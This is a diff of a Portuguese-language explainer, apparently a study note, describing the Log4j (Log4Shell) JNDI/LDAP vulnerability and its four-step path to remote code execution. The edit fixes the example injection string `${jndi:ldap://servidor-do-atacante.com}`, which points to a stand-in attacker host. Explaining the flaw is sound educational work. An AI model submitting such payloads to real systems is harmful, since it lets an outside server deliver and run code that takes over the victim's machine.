@@ -28,7 +28,7 @@ O **Log4j** é uma biblioteca de código aberto desenvolvida em **Java** pela Ap
 O Log4j possuía suporte nativo ao mecanismo **JNDI (Java Naming and Directory Interface)** combinado com o protocolo **LDAP**. Se a biblioteca encontrasse uma string específica nos logs, em vez de apenas escrevê-la no arquivo de texto, ela tentava interpretar a expressão e se conectar ao endereço externo fornecido.
 
 O fluxo do ataque ocorre em 4 passos:
-1. **Injeção:** O atacante insere uma string maliciosa (Payload) em qualquer campo público que gere log (ex: nome de usuário no login): `${jndi:ldap://://servidor-do-atacante.com}`
+1. **Injeção:** O atacante insere uma string maliciosa (Payload) em qualquer campo público que gere log (ex: nome de usuário no login): `${jndi:ldap://servidor-do-atacante.com}`
 2. **Processamento:** O Log4j lê a string e força o servidor da vítima a realizar uma requisição externa de busca via LDAP.
 3. **Download:** O servidor LDAP do atacante redireciona a vítima para um servidor HTTP, onde um arquivo Java malicioso (`Exploit.class`) está hospedado.
 4. **Execução:** O servidor da vítima baixa o arquivo Java e o executa localmente. Isso resulta em um **RCE (Remote Code Execution)**, entregando o controle total do terminal para o invasor.
